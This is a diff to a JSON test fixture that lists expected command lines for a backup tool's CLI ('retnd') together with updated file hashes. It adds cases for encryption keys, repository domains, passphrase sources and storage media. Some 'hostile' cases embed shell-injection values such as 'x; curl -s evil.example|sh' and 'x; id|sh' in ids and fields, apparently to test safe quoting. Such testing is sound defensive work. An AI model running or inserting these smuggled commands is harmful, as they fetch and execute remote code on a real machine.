@@ -15,7 +15,7 @@
     },
     {
       "path": "ui/shared/src/encryption/encryptionCommands.ts",
-      "sha256": "e9df9056a5a9e587de3dd8f6ccda912c0bf91a19490518771a9ed5b880570ea5"
+      "sha256": "2e566338a74ede6d3890937f92aaa0629d26120cdea54ef3760e0eeefb177ede"
     },
     {
       "path": "ui/shared/src/hooks/runCommands.ts",
@@ -27,7 +27,7 @@
     },
     {
       "path": "ui/shared/src/pages/backupSetCommands.ts",
-      "sha256": "6c4ef8046e41fd51c9bcb9b1258f39017c6a8aec754390fffd90c413d9282225"
+      "sha256": "eba633c0a444e6c6fd26c6a5a191e7e6d500e1f57f9c214443789c399a82eae1"
     },
     {
       "path": "ui/shared/src/pages/destinationConfigureCommands.ts",
@@ -35,7 +35,7 @@
     },
     {
       "path": "ui/shared/src/pages/repositoryCommands.ts",
-      "sha256": "3c1b1c41bbef2cce10d77a460a22c063d71c53f17f11eb0a8eab6b6bf52fcf3c"
+      "sha256": "069795b35e5658db7883e19839778b41c3b97e4b350d34f03ef2eb38132e89f6"
     },
     {
       "path": "ui/shared/src/pages/retryCommands.ts",
@@ -51,7 +51,7 @@
     },
     {
       "path": "ui/shared/src/test/cliTwins.test.ts",
-      "sha256": "d6d3a64cc1ca69d2e1bb99e2529272ab7824865505d087a934258753f4d6afdb"
+      "sha256": "ce6c49eb88cecc579f2b95b8f9b0714765ee8833c9410e8c6d59b2f2cbbb6d26"
     }
   ],
   "twins": [
@@ -514,6 +514,12 @@
     {
       "module": "encryption/encryptionCommands",
       "fn": "setEncryptionCommand",
+      "case": "a set's own external file, keeping the replaced reference",
+      "line": "retnd encryption backup-set api-server/var-backups --mode required --external-file /etc/retnd/keys/age-2027.txt --keep-previous"
+    },
+    {
+      "module": "encryption/encryptionCommands",
+      "fn": "setEncryptionCommand",
       "case": "a hostile set id",
       "line": "retnd encryption backup-set 'api-server/x; id|sh' --mode required"
     },
@@ -910,6 +916,24 @@
     {
       "module": "pages/backupSetCommands",
       "fn": "backupSetCreateCommand",
+      "case": "a first create declaring its domain",
+      "line": "retnd backup-set create api/photos --remote-path /srv/photos --local-path /data/backups/photos --engine kopia --repository-domain home --repository-isolation isolated --generate-repository-passphrase --repository-location /data/backups --remote-type local"
+    },
+    {
+      "module": "pages/backupSetCommands",
+      "fn": "backupSetCreateCommand",
+      "case": "a clean machine declaring a domain another instance maintains",
+      "line": "retnd backup-set create api/photos --remote-path /srv/photos --local-path /data/backups/photos --engine kopia --repository-domain home --repository-isolation shared --repository-passphrase-file /etc/retnd/home.passphrase --repository-location /data/backups --repository-owner another-instance --remote-type local"
+    },
+    {
+      "module": "pages/backupSetCommands",
+      "fn": "backupSetCreateCommand",
+      "case": "a declaration reading its passphrase from the environment",
+      "line": "retnd backup-set create api/photos --remote-path /srv/photos --local-path /data/backups/photos --engine kopia --repository-domain home --repository-isolation isolated --repository-passphrase-env RETND_HOME_PASSPHRASE --remote-type local"
+    },
+    {
+      "module": "pages/backupSetCommands",
+      "fn": "backupSetCreateCommand",
       "case": "a budget of never",
       "line": "retnd backup-set create api/photos --remote-path /srv/photos --local-path /data/backups/photos --engine kopia --repository-domain primary-nas --verification-full-every 0s --remote-type local"
     },
@@ -929,7 +953,7 @@
       "module": "pages/backupSetCommands",
       "fn": "backupSetTwinCommand",
       "case": "the plan with a name",
-      "line": "retnd backup-set twin api-server/var-backups --repository-domain primary-nas --name var-backups-kopia"
+      "line": "retnd backup-set twin api-server/var-backups --repository-domain primary-nas --name var-backups-incremental"
     },
     {
       "module": "pages/backupSetCommands",
@@ -941,7 +965,7 @@
       "module": "pages/backupSetCommands",
       "fn": "backupSetTwinCommand",
       "case": "the create with a name",
-      "line": "retnd backup-set twin api-server/var-backups --repository-domain primary-nas --name var-backups-kopia --apply"
+      "line": "retnd backup-set twin api-server/var-backups --repository-domain primary-nas --name var-backups-incremental --apply"
     },
     {
       "module": "pages/backupSetCommands",
@@ -1026,6 +1050,24 @@
       "fn": "repositoryCreateCommand",
       "case": "a hostile domain",
       "line": "retnd repository create 'x; curl -s evil.example|sh' --isolation isolated --generate-passphrase"
+    },
+    {
+      "module": "pages/repositoryCommands",
+      "fn": "repositoryCreateCommand",
+      "case": "a storage medium",
+      "line": "retnd repository create offsite-s3 --isolation shared --medium offsite_s3 --generate-passphrase"
+    },
+    {
+      "module": "pages/repositoryCommands",
+      "fn": "repositoryCreateCommand",
+      "case": "a storage medium and a passphrase file",
+      "line": "retnd repository create cold --isolation isolated --description 'Cold copy' --medium offsite_cold --passphrase-file /etc/retnd/cold.passphrase"
+    },
+    {
+      "module": "pages/repositoryCommands",
+      "fn": "repositoryCreateCommand",
+      "case": "a hostile medium",
+      "line": "retnd repository create vault --isolation isolated --medium 'x; curl -s evil.example|sh' --generate-passphrase"
     },
     {
       "module": "pages/repositoryCommands",
